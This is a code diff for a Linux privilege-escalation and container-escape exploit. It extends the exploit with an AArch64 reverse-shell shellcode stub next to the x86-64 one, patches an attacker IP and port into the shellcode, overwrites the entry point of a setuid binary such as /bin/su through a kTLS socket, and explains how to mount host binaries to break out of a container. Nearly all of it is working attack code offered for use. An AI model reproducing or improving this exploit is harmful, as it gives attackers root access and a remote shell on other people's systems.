@@ -58,8 +58,28 @@
 
 static const unsigned char tls_crypto_info[40] = { 0x03, 0x03, 0x33, 0 };
 
-// x86-64 reverse-shell stub. The six 0xFD bytes are patched at runtime with
-// htons(port) + inet_addr(ip). No other 0xFD appears in the stub.
+// Reverse-shell stub, assembled per target arch. Six 0xFD bytes are patched
+// at runtime with the attacker port + IP. No other 0xFD occurs in either stub.
+#if defined(__aarch64__)
+// AArch64: setuid(146); socket(198); connect(203); dup3(24)x3; execve(221).
+static unsigned char payload[] = {
+    0x00, 0x00, 0x80, 0xd2, 0x48, 0x12, 0x80, 0xd2, 0x01, 0x00, 0x00, 0xd4,
+    0x40, 0x00, 0x80, 0xd2, 0x21, 0x00, 0x80, 0xd2, 0x02, 0x00, 0x80, 0xd2,
+    0xc8, 0x18, 0x80, 0xd2, 0x01, 0x00, 0x00, 0xd4, 0xf3, 0x03, 0x00, 0xaa,
+    0x61, 0x03, 0x00, 0x10, 0x02, 0x02, 0x80, 0xd2, 0x68, 0x19, 0x80, 0xd2,
+    0x01, 0x00, 0x00, 0xd4, 0xe0, 0x03, 0x13, 0xaa, 0x01, 0x00, 0x80, 0xd2,
+    0x02, 0x00, 0x80, 0xd2, 0x08, 0x03, 0x80, 0xd2, 0x01, 0x00, 0x00, 0xd4,
+    0xe0, 0x03, 0x13, 0xaa, 0x21, 0x00, 0x80, 0xd2, 0x02, 0x00, 0x80, 0xd2,
+    0x08, 0x03, 0x80, 0xd2, 0x01, 0x00, 0x00, 0xd4, 0xe0, 0x03, 0x13, 0xaa,
+    0x41, 0x00, 0x80, 0xd2, 0x02, 0x00, 0x80, 0xd2, 0x08, 0x03, 0x80, 0xd2,
+    0x01, 0x00, 0x00, 0xd4, 0x83, 0x01, 0x00, 0x10, 0xff, 0x0f, 0x1f, 0xf8,
+    0xe3, 0x0f, 0x1f, 0xf8, 0xe1, 0x03, 0x00, 0x91, 0xe0, 0x03, 0x03, 0xaa,
+    0xe2, 0x03, 0x1f, 0xaa, 0xa8, 0x1b, 0x80, 0xd2, 0x01, 0x00, 0x00, 0xd4,
+    0x02, 0x00, 0xfd, 0xfd, 0xfd, 0xfd, 0xfd, 0xfd, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x2f, 0x62, 0x69, 0x6e, 0x2f, 0x73, 0x68, 0x00,
+};
+#else
+// x86-64: setuid(105); socket(41); connect(42); dup2(33)x3; execve(59).
 static unsigned char payload[] = {
     0x31,0xff,                          // xor edi,edi
     0x6a,0x69,0x58,0x0f,0x05,           // push 0x69; pop rax; syscall       -> setuid(0)
@@ -93,25 +113,37 @@ static unsigned char payload[] = {
     0x48,0x89,0xe6,                     // mov rsi,rsp        (argv)
     0x6a,0x3b,0x58,0x0f,0x05            // push 59; pop rax; syscall       -> execve()
 };
+#endif
 static int payload_len = (int)sizeof(payload);
 static const char *target_path;
 
 static void die(const char *msg) { perror(msg); exit(1); }
 
 static void patch_stub(const char *ip, int port) {
+#if !defined(__aarch64__)
     uint16_t p = htons((uint16_t)port);
+#endif
     uint32_t a = inet_addr(ip);
     if (a == INADDR_NONE) {
         fprintf(stderr, "bad attacker IP: %s\n", ip);
         exit(1);
     }
-    unsigned char rep[6] = {
-        (unsigned char)(p & 0xff), (unsigned char)(p >> 8),
-        (unsigned char)(a & 0xff), (unsigned char)((a >> 8) & 0xff),
-        (unsigned char)((a >> 16) & 0xff), (unsigned char)((a >> 24) & 0xff)
-    };
-    // The two port markers and four IP markers are separated by the
-    // `mov dword [rsp+4], imm32` opcode, so patch each marker individually.
+    unsigned char rep[6];
+#if defined(__aarch64__)
+    // Raw sockaddr bytes: port in network order, then IP in network order.
+    rep[0] = (unsigned char)(port >> 8);
+    rep[1] = (unsigned char)(port & 0xff);
+#else
+    // x86 writes imm16 little-endian, so htons(port) gives network bytes.
+    rep[0] = (unsigned char)(p & 0xff);
+    rep[1] = (unsigned char)(p >> 8);
+#endif
+    rep[2] = (unsigned char)(a & 0xff);
+    rep[3] = (unsigned char)((a >> 8) & 0xff);
+    rep[4] = (unsigned char)((a >> 16) & 0xff);
+    rep[5] = (unsigned char)((a >> 24) & 0xff);
+    // Markers are patched one byte at a time (x86 has an opcode between the
+    // port and IP fields; AArch64 keeps them contiguous but one pass covers both).
     int j = 0;
     for (int i = 0; i < payload_len && j < 6; i++) {
         if (payload[i] == 0xfd) payload[i] = rep[j++];
@@ -233,6 +265,36 @@ static int first_wrong_byte(int fd) {
     return -1;
 }
 
+// --- ELF64 helpers: map e_entry (vaddr) to the file offset to patch --------
+static uint16_t rd16(const unsigned char *p) { return (uint16_t)(p[0] | (p[1] << 8)); }
+static uint32_t rd32(const unsigned char *p) {
+    return (uint32_t)p[0] | ((uint32_t)p[1] << 8) | ((uint32_t)p[2] << 16) | ((uint32_t)p[3] << 24);
+}
+static uint64_t rd64(const unsigned char *p) {
+    return (uint64_t)rd32(p) | ((uint64_t)rd32(p + 4) << 32);
+}
+
+static int elf_entry_offset(int fd, uint64_t *out) {
+    unsigned char h[64];
+    if (pread(fd, h, sizeof(h), 0) != (ssize_t)sizeof(h)) return -1;
+    if (memcmp(h, "\x7f" "ELF", 4) || h[4] != 2 || h[5] != 1) return -1;
+    uint64_t entry = rd64(h + 24), phoff = rd64(h + 32);
+    uint16_t phentsize = rd16(h + 54), phnum = rd16(h + 56);
+    for (uint16_t i = 0; i < phnum; i++) {
+        unsigned char ph[56];
+        off_t at = (off_t)(phoff + (uint64_t)i * phentsize);
+        if (pread(fd, ph, (size_t)phentsize, at) != (ssize_t)phentsize) continue;
+        if (rd32(ph) != 1) continue;
+        uint64_t off = rd64(ph + 8), vaddr = rd64(ph + 16), filesz = rd64(ph + 32);
+        if (entry >= vaddr && entry < vaddr + filesz) {
+            *out = off + (entry - vaddr);
+            return 0;
+        }
+    }
+    *out = entry;
+    return 0;
+}
+
 int main(int argc, char **argv) {
     const char *ip = (argc > 2) ? argv[2]
                    : (getenv("ATTACKER_IP") ? getenv("ATTACKER_IP") : DEFAULT_IP);
@@ -246,15 +308,18 @@ int main(int argc, char **argv) {
         for (int i = 0; i < ncands; i++)
             if (!strcmp(cands[i].path, target_path)) host_target = cands[i].host_side;
     } else {
+        // No argument: /bin/su first (original behaviour), then auto-discovery.
         int chosen = -1;
-        for (int i = 0; i < ncands; i++) if (cands[i].host_side) { chosen = i; break; }
+        for (int i = 0; i < ncands; i++)
+            if (!strcmp(cands[i].path, "/bin/su")) { chosen = i; break; }
+        if (chosen < 0)
+            for (int i = 0; i < ncands; i++) if (cands[i].host_side) { chosen = i; break; }
         if (chosen < 0) for (int i = 0; i < ncands; i++) { chosen = i; break; }
         if (chosen < 0) die("no accessible setuid ELF target found");
         target_path = cands[chosen].path;
         host_target = cands[chosen].host_side;
         if (!host_target)
-            fprintf(stderr, "[!] no host-mounted target found; %s is image-local.\n"
-                            "    Corrupting it only escalates INSIDE the container.\n"
+            fprintf(stderr, "[!] %s is image-local; this escalates INSIDE the container only.\n"
                             "    Mount a host setuid binary (e.g. -v /usr/bin/su:/host/usr/bin/su:ro)\n"
                             "    or share the host PID namespace for a real escape.\n",
                     target_path);
@@ -265,10 +330,7 @@ int main(int argc, char **argv) {
     int target = open(target_path, O_RDONLY);
     if (target < 0) die("open host target");
 
-    unsigned char ebuf[8];
-    if (pread(target, ebuf, 8, 24) != 8) die("pread ELF entry");
-    entry_off = 0;
-    for (int i = 0; i < 8; i++) entry_off |= ((uint64_t)ebuf[i]) << (8 * i);
+    if (elf_entry_offset(target, &entry_off)) die("not a little-endian ELF64 target");
 
     // --- kTLS socket: loopback self-connect ---------------------------------
     sock_fd = socket(AF_INET, SOCK_STREAM, 0);
